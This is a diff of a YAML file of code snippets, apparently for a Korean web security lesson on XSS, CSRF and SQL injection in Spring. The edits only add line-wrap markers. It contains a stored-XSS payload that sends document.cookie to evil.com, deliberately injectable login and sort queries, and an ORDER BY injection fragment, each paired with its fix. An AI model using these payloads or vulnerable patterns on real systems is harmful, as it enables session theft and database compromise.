@@ -39,7 +39,7 @@ covers:
   - {topic: '요청 수 제한과 무차별 대입 막기', where: '다루지 않음: 처리율 제한(A 과정)'}
 codes:
   review: |-
-    @GetMapping(value = "/reviews/{id}",
+    @GetMapping(value = "/reviews/{id}",⤶
         produces = "text/html")
     String show(@PathVariable long id) {
       Review r = reviews.find(id);
@@ -47,12 +47,12 @@ codes:
     }
   attack: |-
     맛있어요<script>
-    fetch("https://evil.com/?c="
+    fetch("https://evil.com/?c="⤶
       + document.cookie)
     </script>
   escaped: |-
     return "<p>"
-        + [[HtmlUtils.htmlEscape]](
+        + [[HtmlUtils.htmlEscape]](⤷
             r.content())
         + "</p>";
   csrfForm: |-
@@ -75,15 +75,15 @@ codes:
     productId=7
   originCheck: |-
     String origin = req.getHeader("Origin");
-    boolean ours =
+    boolean ours =⤶
         "https://shop.com".equals(origin);
-    if (!"GET".equals(req.getMethod())
+    if (!"GET".equals(req.getMethod())⤶
         && origin != null && [[!ours]]) {
       res.sendError(403);
       return false;
     }
   login: |-
-    String sql =
+    String sql =⤶
         "SELECT * FROM member "
         + "WHERE email = '" + [[email]] + "' "
         + "AND password = '" + [[pw]] + "'";
@@ -98,7 +98,7 @@ codes:
     String sql = "SELECT * FROM member "
         + "WHERE email = [[?]] "
         + "AND password = [[?]]";
-    PreparedStatement ps =
+    PreparedStatement ps =⤶
         conn.prepareStatement(sql);
     ps.setString(1, email);
     ps.setString(2, pw);
@@ -130,7 +130,7 @@ codes:
     <p [[th:utext]]="${review.content}"></p>
   sortMistake: |-
     @GetMapping("/products")
-    List<String> list(
+    List<String> list(⤷
         @RequestParam String sort) {
       return jdbc.queryForList(
           "SELECT name FROM product "
@@ -145,7 +145,7 @@ codes:
       LIKE 'a%' THEN price ELSE -price END)
     sort=(... LIKE 'b%' ...)
   sortFixed: |-
-    private static final Set<String>
+    private static final Set<String>⤶
         SORTABLE = Set.of("price", "name");
 
     if (![[SORTABLE.contains(sort)]]) {
